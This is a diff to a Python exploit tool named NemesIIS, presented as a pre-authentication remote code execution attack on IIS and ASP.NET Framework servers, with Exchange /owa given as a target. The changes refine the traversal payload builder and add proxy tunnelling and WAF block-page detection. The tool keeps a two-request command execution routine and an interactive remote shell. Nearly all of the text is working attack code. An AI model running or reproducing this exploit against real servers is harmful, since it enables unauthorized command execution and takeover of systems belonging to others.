@@ -373,31 +373,31 @@ def vb_read(nonce="", quote=UQ, sep=LS):
         f"'{nonce}"
     )
 
-def build_path_dinosn(vb, winsxs_dir, nonce="", walkout=4):
-    """dinosn path: /... traversal to a WinSxS dir name or an absolute page path, body marker."""
+def build_path_dinosn(vb, winsxs_dir, nonce="", walkout=8, token="/(X(A))/"):
+    """Universal path: /... traversal to a WinSxS dir name or an absolute page path."""
     # AabyssZG style: don't encode these chars
     # safe chars: : , ) = ( . { }
     enc = urllib.parse.quote(vb, safe=":,)=('")
-    pad = "s" * 42
     target = winsxs_dir if winsxs_dir.startswith("/") else f"/Windows/WinSxS/{winsxs_dir}/default.aspx"
+    # The stale query pointer moves pad + 3 tail characters into the path, so every
+    # ".." that has to pop a segment needs three pad characters of its own.
+    depth = walkout + target.count("/") + 2
+    pad = "s" * max(42, 3 * depth - 3)
     return (
-        f"/(X(A))/{enc}"
-        + ("/.../..." * walkout)
+        f"{token}{enc}"
+        + ("/..." * walkout)
         + target
         + f"/{pad}/..?"
-        + ("\\.." * 14)
+        + ("\\.." * depth)
         + "?x"
     )
 
-def build_path(vb, winsxs, depth=14, pad="s", token="/(X(A))/", dbl=False):
-    enc = urllib.parse.quote(vb, safe="")
-    if dbl:
-        enc = urllib.parse.quote(enc, safe="")
-    back = "/".join([".."] * depth)
-    pad_seg = pad * 40
-    return f"{token}:{enc}'{winsxs}/{pad_seg}/..?\\{back}?x"
-
 # ── HTTP ────────────────────────────────────────────────
+def split_proxy(proxy):
+    """proxy format: host:port or http://host:port."""
+    host, _, port = proxy.split("://", 1)[-1].split("/", 1)[0].rpartition(":")
+    return host, int(port or 8080)
+
 def raw_request(url, path, timeout=20, verify=False, verbose=False, proxy=None, extra_headers=None):
     """Raw socket request. proxy format: host:port. extra_headers: dict of additional headers."""
     parsed = urlsplit(url)
@@ -406,14 +406,20 @@ def raw_request(url, path, timeout=20, verify=False, verbose=False, proxy=None, 
     host = parsed.hostname
     port = parsed.port or (443 if parsed.scheme == "https" else 80)
     host_hdr = f"{host}:{port}" if parsed.port else host
-    base = parsed.path.rstrip("/")
+    target = parsed.path.rstrip("/") + path
 
     extra = ""
     if extra_headers:
         for k, v in extra_headers.items():
             extra += f"{k}: {v}\r\n"
+    if proxy:
+        peer = split_proxy(proxy)
+        request_target = target if parsed.scheme == "https" else f"{parsed.scheme}://{host_hdr}{target}"
+    else:
+        peer = (host, port)
+        request_target = target
     req = (
-        f"GET {base}{path} HTTP/1.1\r\n"
+        f"GET {request_target} HTTP/1.1\r\n"
         f"Host: {host_hdr}\r\n"
         "User-Agent: Mozilla/5.0 (NemesIIS)\r\n"
         "Accept: */*\r\n"
@@ -424,8 +430,21 @@ def raw_request(url, path, timeout=20, verify=False, verbose=False, proxy=None, 
 
     start = time.perf_counter()
     try:
-        sock = socket.create_connection((host, port), timeout=timeout)
+        sock = socket.create_connection(peer, timeout=timeout)
         sock.settimeout(timeout)
+        if proxy and parsed.scheme == "https":
+            connect = f"{host}:{port}"
+            sock.sendall(f"CONNECT {connect} HTTP/1.1\r\nHost: {connect}\r\n\r\n".encode("ascii"))
+            head = b""
+            while b"\r\n\r\n" not in head:
+                chunk = sock.recv(4096)
+                if not chunk:
+                    break
+                head += chunk
+            status_line = head.split(b"\r\n", 1)[0]
+            if b" 200" not in status_line:
+                sock.close()
+                return None, {}, b"proxy CONNECT failed: " + status_line
         if parsed.scheme == "https":
             ctx = ssl_ctx(verify)
             sock = ctx.wrap_socket(sock, server_hostname=host)
@@ -442,32 +461,30 @@ def raw_request(url, path, timeout=20, verify=False, verbose=False, proxy=None, 
     except Exception as e:
         return None, {}, str(e).encode()
 
-def baseline(url, timeout=15, verify=False):
-    """Collect baseline response for comparison."""
-    status, headers, body = request(url, "/", timeout, verify)
-    return {
-        "status": status,
-        "body_len": len(body) if body else 0,
-        "elapsed": None
-    }
-
-def request(url, path, timeout=20, verify=False, verbose=False, extra_headers=None):
+def request(url, path, timeout=20, verify=False, verbose=False, extra_headers=None, proxy=None):
     """Standard urllib request."""
     full = url.split("#", 1)[0].split("?", 1)[0].rstrip("/") + path
     if verbose:
         print(c(f"  │ URL len  {len(full)}", C.D))
         print(c(f"  │ Path     {path[:90]}…", C.D))
     ctx = ssl_ctx(verify)
-    req = urllib.request.Request(
-        full,
-        headers={
-            "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36",
-            "Accept": "*/*",
-            "Connection": "close",
-        }
-    )
+    headers = {
+        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36",
+        "Accept": "*/*",
+        "Connection": "close",
+    }
+    headers.update(extra_headers or {})
+    req = urllib.request.Request(full, headers=headers)
     try:
-        with urllib.request.urlopen(req, timeout=timeout, context=ctx) as r:
+        if proxy:
+            opener = urllib.request.build_opener(
+                urllib.request.ProxyHandler({"http": proxy, "https": proxy}),
+                urllib.request.HTTPSHandler(context=ctx),
+            )
+            r = opener.open(req, timeout=timeout)
+        else:
+            r = urllib.request.urlopen(req, timeout=timeout, context=ctx)
+        with r:
             return r.status, dict(r.headers), r.read(8192)
     except urllib.error.HTTPError as e:
         body = b""
@@ -479,15 +496,30 @@ def request(url, path, timeout=20, verify=False, verbose=False, extra_headers=No
     except Exception as e:
         return None, {}, str(e).encode()
 
+def print_request(url, path, timeout=20, verify=False, verbose=False, proxy=None, extra_headers=None):
+    """Dry-run stand-in for the senders: shows the request, sends nothing."""
+    print(c(f"  │ GET {url.split('?', 1)[0].rstrip('/')}{path}", C.D))
+    for k, v in (extra_headers or {}).items():
+        print(c(f"  │ {k}: {v}", C.D))
+    return None, {}, b""
+
+WAF_BLOCK_SIGS = (
+    "web page blocked", "attack id:", "request blocked", "you have been blocked",
+    "used cloudflare to restrict access", "incapsula incident id", "imperva security service",
+)
+
+def waf_block(body):
+    """True when the response is a WAF block page rather than the target answering."""
+    text = (body.decode("utf-8", "ignore") if isinstance(body, bytes) else str(body)).lower()
+    return any(sig in text for sig in WAF_BLOCK_SIGS)
+
 # ── Check ───────────────────────────────────────────────
-# ── Check ───────────────────────────────────────────────
-def check(url, timeout=15, verify=False, depth=14,
-          json_out=False, verbose=False, scan=False, bypass=False,
-          use_body=False, use_raw=False, walkout=4):
-    do_req = raw_request if use_raw else request
+def check(url, timeout=15, verify=False, json_out=False, verbose=False, scan=False, bypass=False,
+          use_body=False, use_raw=False, walkout=8, proxy=None, dry_run=False, nonce=None):
+    do_req = print_request if dry_run else (raw_request if use_raw else request)
 
     if use_body:
-        nonce = rand_marker(8)
+        nonce = nonce or rand_marker(8)
         vb = vb_body(nonce)
         paths = WINSXS_DIRS + tuple(WEBADMIN_FILES) if (scan or bypass) else WINSXS_DIRS[:5]
         print(c(f"  Target   {url}", C.C))
@@ -498,7 +530,8 @@ def check(url, timeout=15, verify=False, depth=14,
 
         result = {
             "target": url, "status": None, "vulnerable": False,
-            "evidence": None, "timestamp": datetime.now(timezone.utc).isoformat()
+            "waf_blocked": 0, "evidence": None,
+            "timestamp": datetime.now(timezone.utc).isoformat()
         }
 
         for dname in paths:
@@ -506,7 +539,7 @@ def check(url, timeout=15, verify=False, depth=14,
             if verbose:
                 print(c(f"  ├─ {dname[:50]}…", C.D), end=" ")
 
-            status, headers, body = do_req(url, path, timeout, verify, verbose)
+            status, headers, body = do_req(url, path, timeout, verify, verbose, proxy=proxy)
             if status is None:
                 if verbose:
                     print(c("FAIL", C.R))
@@ -537,9 +570,18 @@ def check(url, timeout=15, verify=False, depth=14,
                     print(json.dumps(result, indent=2))
                 return result
 
+            if waf_block(body):
+                result["waf_blocked"] += 1
+                if verbose:
+                    print(c("  │ WAF block page", C.Y))
+
         print()
-        print(c("  ╭─ Not vulnerable", C.R))
-        print(c("  │  no NEMESIIS-RCE marker in body", C.D))
+        if result["waf_blocked"]:
+            print(c(f"  ╭─ Blocked by WAF ({result['waf_blocked']} block page{'' if result['waf_blocked'] == 1 else 's'})", C.Y))
+            print(c("  │  the exploit did not reach the target; patch status unknown", C.D))
+        else:
+            print(c("  ╭─ Not vulnerable", C.R))
+            print(c("  │  no NEMESIIS-RCE marker in body", C.D))
         print(c("  ╰─", C.Y))
         if json_out:
             print(json.dumps(result, indent=2))
@@ -550,8 +592,6 @@ def check(url, timeout=15, verify=False, depth=14,
     quotes = [UQ, UQ2] if bypass else [UQ]
     seps   = [LS, LS2] if bypass else [LS]
     tokens = TOKENS if bypass else ["/(X(A))/"]
-    dbls   = [False, True] if bypass else [False]
-    depths = list(range(8, 20)) if scan else [depth]
     paths  = WINSxS if (scan or bypass) else [WINSxS[0]]
 
     print(c(f"  Target   {url}", C.C))
@@ -560,89 +600,97 @@ def check(url, timeout=15, verify=False, depth=14,
 
     result = {
         "target": url, "marker": marker, "status": None,
-        "vulnerable": False, "evidence": None,
+        "vulnerable": False, "waf_blocked": 0, "evidence": None,
         "timestamp": datetime.now(timezone.utc).isoformat()
     }
 
     for ws in paths:
-        for d in depths:
-            for tok in tokens:
-                for q in quotes:
-                    for s in seps:
-                        for dbl in dbls:
-                            vb = vb_check(marker, q, s)
-                            path = build_path(vb, ws, d, token=tok, dbl=dbl)
+        for tok in tokens:
+            for q in quotes:
+                for s in seps:
+                    path = build_path_dinosn(":" + vb_check(marker, q, s), ws, walkout=walkout, token=tok)
 
-                            if verbose:
-                                print(c(f"  ├─ d={d} tok={tok[2:4]}", C.D), end=" ")
+                    if verbose:
+                        print(c(f"  ├─ {ws[:44]}… tok={tok[2:4]}", C.D), end=" ")
 
-                            status, headers, body = do_req(url, path, timeout, verify, verbose)
-                            if status is None:
-                                continue
+                    status, headers, body = do_req(url, path, timeout, verify, verbose, proxy=proxy)
+                    if status is None:
+                        if verbose:
+                            print(c("FAIL", C.R))
+                        continue
 
-                            if verbose:
-                                print(c(f"HTTP {status}", C.G if status == 200 else C.R))
+                    if verbose:
+                        print(c(f"HTTP {status}", C.G if status == 200 else C.R))
 
-                            hit = any(marker in str(v) for v in headers.values())
-                            if hit and status == 200:
-                                result.update({
-                                    "vulnerable": True, "status": status,
-                                    "depth": d, "winsxs": ws, "token": tok,
-                                    "evidence": f"marker in headers"
-                                })
-                                print()
-                                print(c("  ╭─ VULNERABLE", C.G))
-                                print(c(f"  │  marker found in headers", C.G))
-                                print(c("  ╰─", C.G))
-                                if json_out:
-                                    print(json.dumps(result, indent=2))
-                                return result
+                    hit = any(marker in str(v) for v in headers.values())
+                    if hit and status == 200:
+                        result.update({
+                            "vulnerable": True, "status": status,
+                            "winsxs": ws, "token": tok,
+                            "evidence": f"marker in headers"
+                        })
+                        print()
+                        print(c("  ╭─ VULNERABLE", C.G))
+                        print(c(f"  │  marker found in headers", C.G))
+                        print(c("  │  winsxs: {ws[:40]}…", C.G))
+                        print(c("  ╰─", C.G))
+                        if json_out:
+                            print(json.dumps(result, indent=2))
+                        return result
+
+                    if waf_block(body):
+                        result["waf_blocked"] += 1
+                        if verbose:
+                            print(c("  │ WAF block page", C.Y))
 
     print()
-    print(c("  ╭─ Not vulnerable", C.R))
+    if result["waf_blocked"]:
+        print(c(f"  ╭─ Blocked by WAF ({result['waf_blocked']} block page{'' if result['waf_blocked'] == 1 else 's'})", C.Y))
+        print(c("  │  the exploit did not reach the target; patch status unknown", C.D))
+    else:
+        print(c("  ╭─ Not vulnerable", C.R))
     print(c("  ╰─", C.Y))
     if json_out:
         print(json.dumps(result, indent=2))
     return result
 
 # ── Exec ────────────────────────────────────────────────
-def exec_cmd(url, cmd, timeout=20, verify=False, depth=14, winsxs=None, token="/(X(A))/", use_body=False, use_raw=False, walkout=4):
+def exec_cmd(url, cmd, timeout=20, verify=False, winsxs=None, use_raw=False, walkout=8, proxy=None, dry_run=False):
     """Two-request command execution: spawn + read."""
     nonce = rand_marker(8)
-    do_req = raw_request if use_raw else request
-    
-    # Get winsxs dir name
+    do_req = print_request if dry_run else (raw_request if use_raw else request)
+
     if winsxs:
         dname = winsxs.split("/Windows/WinSxS/")[-1].split("/")[0] if "/WinSxS/" in str(winsxs) else winsxs
     else:
         dname = WINSXS_DIRS[0]
-    
-    # Build command line with output redirection
+
     cmdline = f'/c ({cmd}) > %TEMP%\\o 2> %TEMP%\\e & echo NEMESIIS-END>>%TEMP%\\o'
-    
+
     # Request 1: Spawn
-    vb_s = vb_spawn(nonce)
-    path_s = build_path_dinosn(vb_s, dname, walkout=walkout)
-    
-    # Add X-C header to raw_request
-    status1, headers1, body1 = do_req(url, path_s, timeout, verify, extra_headers={"X-C": cmdline})
-    
+    status1, headers1, body1 = do_req(url, build_path_dinosn(vb_spawn(nonce), dname, walkout=walkout), timeout, verify,
+                                      extra_headers={"X-C": cmdline}, proxy=proxy)
+    if dry_run:
+        do_req(url, build_path_dinosn(vb_read(nonce), dname, walkout=walkout), timeout, verify, proxy=proxy)
+        return None, None, None
+
+    # A WAF block page can come back as 500 too, so it has to be told apart from a real 500.
+    if waf_block(body1):
+        return status1, None, "spawn failed: WAF block page"
     # 200 or 500 both mean the page compiled and Shared Sub New ran.
     # 500 is expected: pathinfo ".." normalization throws AFTER the process starts.
     if status1 is None or status1 not in (200, 500):
         return status1, None, f"spawn failed: HTTP {status1}"
-    
+
     # Wait for command to complete (longer for complex commands)
     time.sleep(1.0)
-    
+
     # Request 2: Read (with retries)
-    vb_r = vb_read(nonce)
-    path_r = build_path_dinosn(vb_r, dname, walkout=walkout)
-    
     out = err_out = None
     status2 = None
     for attempt in range(3):
-        status2, headers2, body2 = do_req(url, path_r, timeout, verify)
+        status2, headers2, body2 = do_req(url, build_path_dinosn(vb_read(nonce), dname, walkout=walkout), timeout, verify,
+                                          proxy=proxy)
         if status2 is not None and body2:
             body_str = body2.decode(errors="ignore")
             if "NEMESIIS-END" in body_str:
@@ -653,14 +701,14 @@ def exec_cmd(url, cmd, timeout=20, verify=False, depth=14, winsxs=None, token="/
                     err_out = parts[1].strip()
                 break
         time.sleep(0.5)
-    
+
     # If no stdout but we have stderr, show it
     if not out and err_out:
         out = f"[stderr] {err_out}"
-    
+
     return status2, out, None
 
-def interactive(url, timeout=20, verify=False, depth=14, winsxs=None, token="/(X(A))/", use_body=False, use_raw=False, walkout=4):
+def interactive(url, timeout=20, verify=False, winsxs=None, use_raw=False, walkout=8, proxy=None, dry_run=False):
     print()
     print(c("  ╭─ interactive shell  (exit to quit)", C.G))
     print(c("  │", C.G))
@@ -675,7 +723,7 @@ def interactive(url, timeout=20, verify=False, depth=14, winsxs=None, token="/(X
         if cmd.lower() in ("exit", "quit", "q"):
             break
         print(c(f"  │  exec  {cmd}", C.Y))
-        status, out, err = exec_cmd(url, cmd, timeout, verify, depth, winsxs, token, use_body, use_raw, walkout=walkout)
+        status, out, err = exec_cmd(url, cmd, timeout, verify, winsxs, use_raw, walkout, proxy, dry_run)
         if err:
             print(c(f"  │  err   {err}", C.R))
         elif out is not None:
@@ -688,52 +736,65 @@ def interactive(url, timeout=20, verify=False, depth=14, winsxs=None, token="/(X
     print(c("  ╰─", C.G))
 
 # ── Main ────────────────────────────────────────────────
+def load_winsxs(path):
+    """Candidates one per line (WinSxS dir name or page path); '#' starts a comment."""
+    with open(path, encoding="utf-8") as fh:
+        return [line.split("#", 1)[0].strip() for line in fh if line.split("#", 1)[0].strip()]
+
 def main():
     p = argparse.ArgumentParser(
         description="NemesIIS (CVE-2026-142748) — Pre-Auth RCE for IIS + ASP.NET Framework"
     )
-    p.add_argument("-u", "--url", required=True, help="Target base URL (a path such as /owa is used as the application root)")
+    p.add_argument("-u", "--url", required=True, help="Target base URL (its path, e.g. /owa, is the application root)")
     p.add_argument("--timeout", type=int, default=20)
     p.add_argument("--verify", action="store_true", help="Verify TLS cert")
     p.add_argument("--json", action="store_true")
-    p.add_argument("--depth", type=int, default=14)
-    p.add_argument("--walkout", type=int, default=4, help="/.../ segments used to leave the web root (4 = default site, 8 = deep roots such as Exchange /owa)")
-    p.add_argument("--scan", action="store_true", help="Scan depths 8-19 + WinSxS paths")
-    p.add_argument("--bypass", action="store_true", help="Try quote/sep/token/encoding variants")
+    p.add_argument("--walkout", type=int, default=8, help="/.../ segments used to leave the web root (default 8; raise only for roots deeper than 8 levels)")
+    p.add_argument("--scan", action="store_true", help="Scan all WinSxS paths")
+    p.add_argument("--bypass", action="store_true", help="Try quote/sep/token variants and all WinSxS paths")
     p.add_argument("-v", "--verbose", action="store_true")
     p.add_argument("--body", action="store_true", help="dinosn style: body marker")
     p.add_argument("--raw", action="store_true", help="Use raw sockets")
     p.add_argument("--cmd", help="Single command")
     p.add_argument("--shell", action="store_true", help="Interactive shell if vulnerable")
     p.add_argument("--proxy", help="HTTP proxy (host:port)")
-    p.add_argument("--base-path", default="/", help="Virtual directory base path")
+    p.add_argument("--base-path", default="/", help="Application root instead of the path in --url, e.g. /owa")
     p.add_argument("--winsxs-file", help="Custom WinSxS candidates file")
     p.add_argument("--dry-run", action="store_true", help="Print requests without sending")
-    p.add_argument("--nonce", help="Fixed nonce for reproducibility")
+    p.add_argument("--nonce", help="Fixed nonce for the check request (reproducibility)")
     args = p.parse_args()
+    if not 1 <= args.walkout <= 32:
+        p.error("--walkout must be between 1 and 32")
+
+    if args.base_path != "/":
+        parsed = urlsplit(args.url)
+        args.url = f"{parsed.scheme}://{parsed.netloc}{args.base_path}"
+
+    global WINSXS_DIRS, WINSxS, WEBADMIN_FILES
+    if args.winsxs_file:
+        WINSXS_DIRS = tuple(load_winsxs(args.winsxs_file))
+        WINSxS = [d if d.startswith("/") else f"/Windows/WinSxS/{d}/default.aspx" for d in WINSXS_DIRS]
+        WEBADMIN_FILES = []
 
     if not args.json:
         print(BANNER)
 
     res = check(
-        args.url, args.timeout, args.verify, args.depth,
-        args.json, args.verbose, args.scan, args.bypass, args.body, args.raw,
-        walkout=args.walkout
+        args.url, args.timeout, args.verify, args.json, args.verbose, args.scan, args.bypass, args.body, args.raw,
+        walkout=args.walkout, proxy=args.proxy, dry_run=args.dry_run, nonce=args.nonce
     )
 
-    if not res.get("vulnerable"):
+    if not res.get("vulnerable") and not (args.dry_run and args.cmd):
         sys.exit(1)
 
-    depth = res.get("depth", args.depth)
     winsxs = res.get("winsxs")
-    token = res.get("token", "/(X(A))/")
-    use_body = args.body or res.get("hostname")
     use_raw = args.raw
 
     if args.cmd:
         print()
         print(c(f"  Exec     {args.cmd}", C.Y))
-        status, out, err = exec_cmd(args.url, args.cmd, args.timeout, args.verify, depth, winsxs, token, use_body, use_raw, walkout=args.walkout)
+        status, out, err = exec_cmd(args.url, args.cmd, args.timeout, args.verify, winsxs, use_raw,
+                                    args.walkout, args.proxy, args.dry_run)
         if err:
             print(c(f"  Error    {err}", C.R))
         elif out:
@@ -742,7 +803,7 @@ def main():
             print(c(f"  No output  (HTTP {status})", C.Y))
 
     if args.shell or (not args.cmd and res.get("vulnerable")):
-        interactive(args.url, args.timeout, args.verify, depth, winsxs, token, use_body, use_raw, walkout=args.walkout)
+        interactive(args.url, args.timeout, args.verify, winsxs, use_raw, args.walkout, args.proxy, args.dry_run)
 
 if __name__ == "__main__":
     main()
